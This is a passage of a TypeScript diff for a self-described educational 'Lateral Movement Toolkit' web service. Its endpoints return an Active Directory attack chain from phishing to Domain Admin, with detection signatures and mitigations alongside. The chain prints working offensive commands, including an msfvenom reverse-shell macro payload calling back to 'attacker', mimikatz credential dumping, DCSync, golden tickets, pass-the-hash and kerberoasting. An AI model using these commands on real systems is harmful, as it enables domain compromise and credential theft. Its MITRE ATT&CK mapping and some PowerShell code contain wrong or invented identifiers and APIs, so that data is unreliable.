+  1381→          "",
+  1382→          "# PowerView: Find DCSync rights",
+  1383→          "Get-DomainObjectAcl -ResolveGUIDs -SearchBase 'DC=corp,DC=local' | Where {$_.ObjectTypeName -eq 'Domain'} | Where {$_.ActiveDirectoryRights -match 'Replication'}",
+  1384→          "",
+  1385→          "# Check specific replication rights",
+  1386→          "# DS-Replication-Get-Changes (1131f6aa-9c07-11d1-f79f-00c04fc2dcd2)",
+  1387→          "# DS-Replication-Get-Changes-All (1131f6ad-9c07-11d1-f79f-00c04fc2dcd2)",
+  1388→          "# DS-Replication-Get-Changes-In-Filtered-Set (89e95b76-444d-4c62-991a-0facbeda640c)"
+  1389→        ],
+  1390→        tools: ["BloodHound", "PowerView", "ADSI Edit", "pingcastle"],
+  1391→        indicators: [
+  1392→          "N/A - Read-only analysis"
+  1393→        ]
+  1394→      },
+  1395→      {
+  1396→        step: 5,
+  1397→        name: "AdminSDHolder Abuse",
+  1398→        description: "Identify and exploit AdminSDHolder misconfigurations",
+  1399→        commands: [
+  1400→          "# Query AdminSDHolder ACLs in BloodHound",
+  1401→          "MATCH (n)-[:MemberOf*1..]->(g:Group) WHERE g.highvalue=true MATCH p=(n)-[:AllExtendedRights|AddMember|ForceChangePassword|GenericAll|WriteDACL|WriteOwner|Owns|WriteSPN|ReadLAPSPassword|ReadGMSAPassword]->(m:Domain {name:'CORP.LOCAL'}) RETURN p",
+  1402→          "",
+  1403→          "# PowerView: Check AdminSDHolder",
+  1404→          "Get-ObjectAcl -ResolveGUIDs -DistinguishedName 'CN=AdminSDHolder,CN=System,DC=corp,DC=local'",
+  1405→          "",
+  1406→          "# Find protected groups",
+  1407→          "Get-DomainUser -AdminCount | Select Name",
+  1408→          "",
+  1409→          "# Exploit: Add user to AdminSDHolder ACL",
+  1410→          "$sd = New-Object System.Security.AccessRule.RawSecurityDescriptor('O:BAG:DUD:(A;;GA;;;SID_OF_USER)')",
+  1411→          "$sd | Set-ADSecurityDescriptor -Target 'CN=AdminSDHolder,CN=System,DC=corp,DC=local'"
+  1412→        ],
+  1413→        tools: ["BloodHound", "PowerView", "ActiveDirectory module", "ADSI Edit"],
+  1414→        indicators: [
+  1415→          "Event ID 5136: Modifications to AdminSDHolder container",
+  1416→          "New ACEs appearing in AdminSDHolder SD",
+  1417→          "Protected Groups membership changes"
+  1418→        ]
+  1419→      }
+  1420→    ],
+  1421→    detectionSignatures: [
+  1422→      "SharpHound execution signatures (PowerShell class usage)",
+  1423→      "LDAP queries with specific attribute filters ( BloodHound pattern)",
+  1424→      "SAM-R enumeration from non-domain controllers",
+  1425→      "NetSessionEnum rapid succession calls",
+  1426→      "Modifications to AdminSDHolder container (Event 5136)",
+  1427→      "Delegation changes on sensitive OUs",
+  1428→      "New ACEs granting dangerous rights on high-value targets",
+  1429→      "Changes to protected group membership",
+  1430→      "DS-Replication rights assignment changes"
+  1431→    ],
+  1432→    preventionRecommendations: [
+  1433→      "Regularly analyze BloodHound data to find and remediate attack paths",
+  1434→      "Implement strict delegation controls (constrained/based)",
+  1435→      "Review and minimize AdminSDHolder inheritance",
+  1436→      "Remove unnecessary ACLs on Domain object",
+  1437→      "Implement Tiered Administration (Zero Trust model)",
+  1438→      "Monitor for SharpHound/Recon activity (baseline normal LDAP patterns)",
+  1439→      "Use Privileged Access Workstations for Tier 0 access",
+  1440→      "Implement Just-In-Time (JIT) access for privileged roles",
+  1441→      "Regularly audit DCSync rights (should be very limited)",
+  1442→      "Deploy honeypot accounts with attractive-looking permissions",
+  1443→      "Enable Advanced Audit Policy for directory service changes"
+  1444→    ],
+  1445→    references: [
+  1446→      "https://bloodhound.readthedocs.io/",
+  1447→      "https://github.com/BloodHoundAD/BloodHound",
+  1448→      "https://github.com/BloodHoundAD/SharpHound",
+  1449→      "https://www.harmj0y.net/blog/redteaming/from-zero-to-domain-admin/"
+  1450→    ]
+  1451→  };
+  1452→}
+  1453→
+  1454→// ============================================================================
+  1455→// MITRE ATT&CK MAPPING
+  1456→// ============================================================================
+  1457→
+  1458→function getMitreTechniques() {
+  1459→  return {
+  1460→    "lateralMovement": [
+  1461→      {
+  1462→        "techniqueId": "T1021",
+  1463→        "name": "Remote Services",
+  1464→        "description": "Remote services such as SMB, RDP, SSH, and WinRM can be used for lateral movement.",
+  1465→        "subtechniques": {
+  1466→          "T1021.001": "Remote Desktop Protocol",
+  1467→          "T1021.002": "SMB/Windows Admin Shares",
+  1468→          "T1021.003": "Distributed Component Object Model",
+  1469→          "T1021.004": "Remote Execution Protocol",
+  1470→          "T1021.005": "VNC",
+  1471→          "T1021.006": "Windows Remote Management"
+  1472→        }
+  1473→      },
+  1474→      {
+  1475→        "techniqueId": "T1550",
+  1476→        "name": "Use Alternate Authentication Material",
+  1477→        "description": "Compromise credentials or credential material to use alternative authentication methods.",
+  1478→        "subtechniques": {
+  1479→          "T1550.001": "Application Access Token",
+  1480→          "T1550.002": "Pass the Hash",
+  1481→          "T1550.003": "Pass the Ticket",
+  1482→          "T1550.004": "Web Session Cookie",
+  1483→          "T1550.005": "Re-use of Session Ticket",
+  1484→          "T1550.006": "Private Key",
+  1485→          "T1550.007": "Device Physical Token"
+  1486→        }
+  1487→      },
+  1488→      {
+  1489→        "techniqueId": "T1558",
+  1490→        "name": "Steal or Forge Kerberos Tickets",
+  1491→        "description": "Steal Kerberos tickets to enable lateral movement or forge tickets for persistence.",
+  1492→        "subtechniques": {
+  1493→          "T1558.001": "Golden Ticket",
+  1494→          "T1558.002": "Silver Ticket",
+  1495→          "T1558.003": "Kerberoasting",
+  1496→          "T1558.004": "AS-REP Roasting",
+  1497→          "T1558.005": "Shadow Credentials"
+  1498→        }
+  1499→      },
+  1500→      {
+  1501→        "techniqueId": "T1078",
+  1502→        "name": "Valid Accounts",
+  1503→        "description": "Obtain and use legitimate credentials for existing accounts.",
+  1504→        "subtechniques": {
+  1505→          "T1078.001": "Default Accounts",
+  1506→          "T1078.002": "Domain Accounts",
+  1507→          "T1078.003": "Local Accounts",
+  1508→          "T1078.004": "Cloud Accounts"
+  1509→        }
+  1510→      },
+  1511→      {
+  1512→        "techniqueId": "T1047",
+  1513→        "name": "Windows Management Instrumentation",
+  1514→        "description": "Abuse WMI to execute commands, harvest information, or establish persistence."
+  1515→      },
+  1516→      {
+  1517→        "techniqueId": "T1053",
+  1518→        "name": "Scheduled Task/Job",
+  1519→        "description": "Abuse scheduling mechanisms for execution or persistence.",
+  1520→        "subtechniques": {
+  1521→          "T1053.005": "Scheduled Task"
+  1522→        }
+  1523→      },
+  1524→      {
+  1525→        "techniqueId": "T1569.002",
+  1526→        "name": "Execution through Tool",
+  1527→        "description": "Execute code through legitimate software tools."
+  1528→      },
+  1529→      {
+  1530→        "techniqueId": "T1539",
+  1531→        "name": "Session Hijacking",
+  1532→        "description": "Take over existing sessions to gain unauthorized access."
+  1533→      },
+  1534→      {
+  1535→        "techniqueId": "T1134",
+  1536→        "name": "Access Token Manipulation",
+  1537→        "description": "Manipulate Windows access tokens to escalate privileges or bypass controls.",
+  1538→        "subtechniques": {
+  1539→          "T1134.001": "Token Impersonation/Theft",
+  1540→          "T1134.002": "Create Process with Token",
+  1541→          "T1134.003": "Make and Impersonate Token",
+  1542→          "T1134.004": "Parent PID Spoofing",
+  1543→          "T1134.005": "SID-History Injection"
+  1544→        }
+  1545→      },
+  1546→      {
+  1547→        "techniqueId": "T1003",
+  1548→        "name": "OS Credential Dumping",
+  1549→        "description": "Attempt to dump credentials stored in the operating system.",
+  1550→        "subtechniques": {
+  1551→          "T1003.001": "LSASS Memory",
+  1552→          "T1003.002": "Security Account Manager",
+  1553→          "T1003.003": "NTDS",
+  1554→          "T1003.004": "LSA Secrets",
+  1555→          "T1003.005": "Cached Domain Credentials",
+  1556→          "T1003.006": "DCSync",
+  1557→          "T1003.007": "DPAPI",
+  1558→          "T1003.008": "/etc/passwd and /etc/shadow"
+  1559→        }
+  1560→      },
+  1561→      {
+  1562→        "techniqueId": "T1087",
+  1563→        "name": "Account Discovery",
+  1564→        "description": "Enumerate local or domain accounts to aid in further targeting.",
+  1565→        "subtechniques": {
+  1566→          "T1087.001": "Local Account",
+  1567→          "T1087.002": "Domain Account",
+  1568→          "T1087.003": "Email Account",
+  1569→          "T1087.004": "Cloud Account"
+  1570→        }
+  1571→      },
+  1572→      {
+  1573→        "techniqueId": "T1482",
+  1574→        "name": "Domain Trust Discovery",
+  1575→        "description": "Enumerate domain trusts to understand the environment."
+  1576→      },
+  1577→      {
+  1578→        "techniqueId": "T1069",
+  1579→        "name": "Permission Groups Discovery",
+  1580→        "description": "Identify group memberships and permission levels.",
+  1581→        "subtechniques": {
+  1582→          "T1069.001": "Domain Groups",
+  1583→          "T1069.002": "Domain Trusts"
+  1584→        }
+  1585→      },
+  1586→      {
+  1587→        "techniqueId": "T1528",
+  1588→        "name": "Steal Application Access Token",
+  1589→        "description": "Steal application access tokens for SSO applications."
+  1590→      },
+  1591→      {
+  1592→        "techniqueId": "T1548",
+  1593→        "name": "Abuse Elevation Control Mechanism",
+  1594→        "description": "Abuse elevation control mechanisms to elevate privileges.",
+  1595→        "subtechniques": {
+  1596→          "T1548.001": "Bypass User Account Control",
+  1597→          "T1548.002": "Bypass UAC using methods"
+  1598→        }
+  1599→      },
+  1600→      {
+  1601→        "techniqueId": "T1574",
+  1602→        "name": "Hijack Execution Flow",
+  1603→        "description": "Hijack execution flow to execute arbitrary code.",
+  1604→        "subtechniques": {
+  1605→          "T1574.001": "DLL Search Order Hijacking",
+  1606→          "T1574.002": "DLL Side-Loading",
+  1607→          "T1574.008": "Path Interception by PATH Environment Variable",
+  1608→          "T1574.010": "Services File Permissions Weakness",
+  1609→          "T1574.011": "Services Registry Permissions Weakness"
+  1610→        }
+  1611→      },
+  1612→      {
+  1613→        techniqueId: "T1644",
+  1614→        name: "Cross-OS Credential Theft",
+  1615→        description: "Steal credentials usable across operating systems."
+  1616→      }
+  1617→    ],
+  1618→    "credentialAccess": [
+  1619→      {
+  1620→        "techniqueId": "T1552",
+  1621→        "name": "Unsecured Credentials",
+  1622→        "description": "Find unsecured credentials in various locations."
+  1623→      },
+  1624→      {
+  1625→        "techniqueId": "T1557",
+  1626→        "name": "Adversary-in-the-Middle",
+  1627→        "description": "Position to intercept network communications."
+  1628→      }
+  1629→    ],
+  1630→    "defenseEvasion": [
+  1631→      {
+  1632→        "techniqueId": "T1140",
+  1633→        "name": "Deobfuscate/Decode Files or Information",
+  1634→        "description": "Deobfuscate files or information to hide artifacts."
+  1635→      },
+  1636→      {
+  1637→        "techniqueId": "T1218",
+  1638→        "name": "Signed Binary Proxy Execution",
+  1639→        "description": "Abuse signed binaries to proxy execution."
+  1640→      },
+  1641→      {
+  1642→        "techniqueId": "T1036",
+  1643→        "name": "Masquerading",
+  1644→        "description": "Manipulate artifacts to evade detection."
+  1645→      }
+  1646→    ]
+  1647→  };
+  1648→}
+  1649→
+  1650→// ============================================================================
+  1651→// FULL CHAIN SIMULATION
+  1652→// ============================================================================
+  1653→
+  1654→function generateFullChainSimulation(config: any): {
+  1655→  scenario: string;
+  1656→  totalSteps: number;
+  1657→  estimatedTime: string;
+  1658→  chain: FullChainStep[];
+  1659→  mitigationSummary: string[];
+  1660→} {
+  1661→  const scenarios = {
+  1662→    "initial-compromise-to-da": {
+  1663→      name: "Initial Compromise to Domain Admin",
+  1664→      steps: [
+  1665→        {
+  1666→          phase: "Initial Access",
+  1667→          technique: "Phishing / Drive-by",
+  1668→          target: "Workstation (WS01)",
+  1669→          description: "Gain initial foothold via spear-phishing attachment or watering hole attack",
+  1670→          command: "python3 -m http.server 80 --directory payloads/",
+  1671→          mitreId: "T1566.001"
+  1672→        },
+  1673→        {
+  1674→          phase: "Execution",
+  1675→          technique: "Macro Execution",
+  1676→          target: "Workstation (WS01)",
+  1677→          description: "Execute payload via Office macro or HTA application",
+  1678→          command: "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=attacker LPORT=4444 -f vba",
+  1679→          mitreId: "T1204.002"
+  1680→        },
+  1681→        {
+  1682→          phase: "Credential Access",
+  1683→          technique: "LSASS Dumping",
+  1684→          target: "Workstation (WS01)",
+  1685→          description: "Dump LSASS memory to extract user credentials/hash",
+  1686→          command: "mimikatz # privilege::debug && sekurlsa::logonpasswords",
+  1687→          mitreId: "T1003.001"
+  1688→        },
+  1689→        {
+  1690→          phase: "Discovery",
+  1691→          technique: "Network Enumeration",
+  1692→          target: "Internal Network",
+  1693→          description: "Enumerate domain structure, identify high-value targets",
+  1694→          command: "SharpHound.exe --CollectionMethods All",
+  1695→          mitreId: "T1018, T1087.002"
+  1696→        },
+  1697→        {
+  1698→          phase: "Lateral Movement",
+  1699→          technique: "Pass-the-Hash",
+  1700→          target: "Server (SRV01)",
+  1701→          description: "Use extracted NTLM hash to move laterally to file server",
+  1702→          command: "psexec.py -hashes :ntlmhash CORP/user@srv01.corp.local",
+  1703→          mitreId: "T1550.002"
+  1704→        },
+  1705→        {
+  1706→          phase: "Credential Access",
+  1707→          technique: "DPAPI Extraction",
+  1708→          target: "Server (SRV01)",
+  1709→          description: "Extract DPAPI master keys to decrypt additional secrets",
+  1710→          command: "mimikatz # crypto::system /save:C:\\keys\\",
+  1711→          mitreId: "T1003.007"
+  1712→        },
+  1713→        {
+  1714→          phase: "Lateral Movement",
+  1715→          technique: "Kerberoasting",
+  1716→          target: "SQL Server (SQL01)",
+  1717→          description: "Request and crack Kerberos service tickets for SQL service account",
+  1718→          command: "Rubeus.exe kerberoast /outfile:hashes.txt && hashcat -m 13100 hashes.txt wordlist.txt",
+  1719→          mitreId: "T1558.003"
+  1720→        },
+  1721→        {
+  1722→          phase: "Privilege Escalation",
+  1723→          technique: "Token Impersonation",
+  1724→          target: "SQL Server (SQL01)",
+  1725→          description: "Impersonate higher-privileged token found on SQL server",
+  1726→          command: "mimikatz # token::elevate /user:CORP\\sqladmin",
+  1727→          mitreId: "T1134.001"
+  1728→        },
+  1729→        {
+  1730→          phase: "Lateral Movement",
+  1731→          technique: "Pass-the-Ticket",
+  1732→          target: "Domain Controller (DC01)",
+  1733→          description: "Use forged or stolen Kerberos ticket to access DC",
+  1734→          command: "Rubeus.exe asktgt /domain:corp.local /user:sqladmin /password:cracked /ptt",
+  1735→          mitreId: "T1550.003"
+  1736→        },
+  1737→        {
+  1738→          phase: "Credential Access",
+  1739→          technique: "DCSync",
+  1740→          target: "Domain Controller (DC01)",
+  1741→          description: "Replicate domain credentials including KRBTGT hash",
+  1742→          command: "mimikatz # lsadump::dcsync /domain:corp.local /user:krbtgt",
+  1743→          mitreId: "T1003.006"
+  1744→        },
+  1745→        {
+  1746→          phase: "Persistence",
+  1747→          technique: "Golden Ticket",
+  1748→          target: "Entire Domain",
+  1749→          description: "Create Golden Ticket for persistent Domain Admin access",
+  1750→          command: "kerberos::golden /user:attacker /domain:corp.local /sid:domain-sid /krbtgt:hash /groups:512 /id:500 /ptt",
+  1751→          mitreId: "T1558.001"
+  1752→        },
+  1753→        {
+  1754→          phase: "Objective Complete",
+  1755→          technique: "Domain Dominance",
+  1756→          target: "Domain (CORP.LOCAL)",
+  1757→          description: "Achieve complete domain compromise with persistent access",
+  1758→          command: "psexec.py CORP.local/attacker@dc01 -k -no-pass",
+  1759→          mitreId: "T1078.002"
+  1760→        }
+  1761→      ]
+  1762→    }
+  1763→  };
+  1764→
+  1765→  const selectedScenario = scenarios["initial-compromise-to-da"];
+  1766→
+  1767→  return {
+  1768→    scenario: selectedScenario.name,
+  1769→    totalSteps: selectedScenario.steps.length,
+  1770→    estimatedTime: "2-8 hours (depending on defenses)",
+  1771→    chain: selectedScenario.steps,
+  1772→    mitigationSummary: [
+  1773→      "Implement email filtering and sandboxing to block initial phishing",
+  1774→      "Enable Attack Surface Reduction (ASR) for macro execution",
+  1775→      "Deploy Credential Guard and LSA Protection (RunAsPPL)",
+  1776→      "Implement network segmentation to limit lateral movement",
+  1777→      "Enable Protected Users group to disable NTLM for privileged accounts",
+  1778→      "Deploy SIEM with behavioral analytics for anomaly detection",
+  1779→      "Monitor for DCSync replication requests (Event 4662)",
+  1780→      "Implement just-in-time (JIT) privileged access",
+  1781→      "Regularly rotate KRBTGT password (twice to invalidate Golden Tickets)",
+  1782→      "Conduct regular Red Team exercises to validate detective controls"
+  1783→    ]
+  1784→  };
+  1785→}
+  1786→
+  1787→// ============================================================================
+  1788→// API ROUTES
+  1789→// ============================================================================
+  1790→
+  1791→// Root endpoint - Service Information
+  1792→app.get('/', (c) => {
+  1793→  return c.json({
+  1794→    service: "Lateral Movement Toolkit",
+  1795→    version: "1.0.0",
+  1796→    description: "Enterprise Lateral Movement Simulation Toolkit for authorized red team exercises and security training",
+  1797→    disclaimer: "⚠️ AUTHORIZED USE ONLY - This toolkit is for authorized penetration testing and security education purposes only.",
+  1798→    endpoints: {
+  1799→      "POST /pth/pass-the-hash": "Simulate Pass-the-Hash attack technique",
+  1800→      "POST /ptt/pass-the-ticket": "Simulate Pass-the-Ticket attack technique",
+  1801→      "POST /kerberoast/enum": "Enumerate kerberoastable accounts and simulate attack",
+  1802→      "POST /credentials/dump": "Simulate credential dumping techniques",
+  1803→      "POST /remote/exec": "Simulate remote execution techniques",
+  1804→      "POST /session/hijack": "Simulate session hijacking techniques",
+  1805→      "GET /domain/trusts": "Analyze domain trust relationships and abuse vectors",
+  1806→      "GET /bloodhound/paths": "Analyze attack paths using BloodHound methodology",
+  1807→      "GET /techniques/mitre": "Get MITRE ATT&CK technique mappings",
+  1808→      "POST /simulate/full-chain": "Generate full lateral movement attack chain simulation"
+  1809→    },
+  1810→    documentation: "Each endpoint returns educational information about attack procedures, detection signatures, and prevention recommendations.",
+  1811→    port: 3066
+  1812→  });
+  1813→});
+  1814→
+  1815→// POST /pth/pass-the-hash
+  1816→app.post('/pth/pass-the-hash', async (c) => {
+  1817→  const body = await c.req.json().catch(() => ({}));
+  1818→  const response = generatePassTheHashResponse(body);
+  1819→  return c.json(response);
+  1820→});
+  1821→
+  1822→// POST /ptt/pass-the-ticket
+  1823→app.post('/ptt/pass-the-ticket', async (c) => {
+  1824→  const body = await c.req.json().catch(() => ({}));
+  1825→  const response = generatePassTheTicketResponse(body);
+  1826→  return c.json(response);
+  1827→});
+  1828→
+  1829→// POST /kerberoast/enum
+  1830→app.post('/kerberoast/enum', async (c) => {
+  1831→  const body = await c.req.json().catch(() => ({}));
+  1832→  const response = generateKerberoastResponse(body);
+  1833→  return c.json(response);
+  1834→});
+  1835→
+  1836→// POST /credentials/dump
+  1837→app.post('/credentials/dump', async (c) => {
+  1838→  const body = await c.req.json().catch(() => ({}));
+  1839→  const response = generateCredentialDumpResponse(body);
+  1840→  return c.json(response);
+  1841→});
+  1842→
+  1843→// POST /remote/exec
+  1844→app.post('/remote/exec', async (c) => {
+  1845→  const body = await c.req.json().catch(() => ({}));
+  1846→  const response = generateRemoteExecResponse(body);
+  1847→  return c.json(response);
+  1848→});
+  1849→
+  1850→// POST /session/hijack
+  1851→app.post('/session/hijack', async (c) => {
+  1852→  const body = await c.req.json().catch(() => ({}));
+  1853→  const response = generateSessionHijackResponse(body);
+  1854→  return c.json(response);
+  1855→});
+  1856→
+  1857→// GET /domain/trusts
+  1858→app.get('/domain/trusts', (c) => {
+  1859→  const response = generateDomainTrustResponse();
+  1860→  return c.json(response);
+  1861→});
+  1862→
+  1863→// GET /bloodhound/paths
+  1864→app.get('/bloodhound/paths', (c) => {
+  1865→  const response = generateBloodhoundPathsResponse();
+  1866→  return c.json(response);
+  1867→});
+  1868→
+  1869→// GET /techniques/mitre
+  1870→app.get('/techniques/mitre', (c) => {
+  1871→  const techniques = getMitreTechniques();
+  1872→  return c.json({
+  1873→    framework: "MITRE ATT&CK",
+  1874→    version: "Enterprise v14",
+  1875→    lastUpdated: "2024",
+  1876→    categories: techniques,
+  1877→    referenceUrl: "https://attack.mitre.org/matrices/enterprise/"
+  1878→  });
+  1879→});
+  1880→
+  1881→// POST /simulate/full-chain
+  1882→app.post('/simulate/full-chain', async (c) => {
+  1883→  const config = await c.req.json().catch(() => ({
+  1884→    scenario: "initial-compromise-to-da",
+  1885→    includeCommands: true,
+  1886→    includeDetection: true
+  1887→  }));
+  1888→  
+  1889→  const simulation = generateFullChainSimulation(config);
+  1890→  return c.json(simulation);
+  1891→});
+  1892→
+  1893→// Health check endpoint
+  1894→app.get('/health', (c) => {
+  1895→  return c.json({
+  1896→    status: "operational",
+  1897→    timestamp: new Date().toISOString(),
+  1898→    uptime: process.uptime()
+  1899→  });
+  1900→});
+  1901→
+  1902→// ============================================================================
+  1903→// START SERVER
+  1904→// ============================================================================
+  1905→
+  1906→console.log(`
+  1907→╔══════════════════════════════════════════════════════════════╗
+  1908→║                                                              ║
+  1909→║   🔐 LATERAL MOVEMENT TOOLKIT                                ║
+  1910→║   ─────────────────────────────                               ║
+  1911→║   Enterprise Security Simulation Service                     ║
+  1912→║                                                              ║
+  1913→║   ⚠️  AUTHORIZED USE ONLY                                   ║
+  1914→║   For Red Team Exercises & Security Training                 ║
+  1915→║                                                              ║
+  1916→╠══════════════════════════════════════════════════════════════╣
+  1917→║                                                              ║
+  1918→║   Port:     3066                                             ║
+  1919→║   Status:   Starting...                                      ║
+  1920→║   Docs:     http://localhost:3066                            ║
+  1921→║                                                              ║
+  1922→╚══════════════════════════════════════════════════════════════╝
+  1923→`);
+  1924→
+  1925→serve({ fetch: app.fetch, port: 3066 }, (info) => {
+  1926→  console.log(`\n✅ Server running on http://localhost:${info.port}`);
+  1927→  console.log(`\n📋 Available Endpoints:`);
+  1928→  console.log(`   GET  /                        - Service Information`);
+  1929→  console.log(`   POST /pth/pass-the-hash       - Pass-the-Hash Simulation`);
+  1930→  console.log(`   POST /ptt/pass-the-ticket     - Pass-the-Ticket Simulation`);
+  1931→  console.log(`   POST /kerberoast/enum         - Kerberoasting Simulation`);
+  1932→  console.log(`   POST /credentials/dump        - Credential Dumping Simulation`);
+  1933→  console.log(`   POST /remote/exec             - Remote Execution Simulation`);
+  1934→  console.log(`   POST /session/hijack          - Session Hijacking Simulation`);
+  1935→  console.log(`   GET  /domain/trusts           - Domain Trust Analysis`);
+  1936→  console.log(`   GET  /bloodhound/paths        - Attack Path Analysis`);
+  1937→  console.log(`   GET  /techniques/mitre        - MITRE ATT&CK Mapping`);
+  1938→  console.log(`   POST /simulate/full-chain     - Full Chain Simulation`);
+  1939→  console.log(`   GET  /health                  - Health Check\n`);
+  1940→});
+  1941→
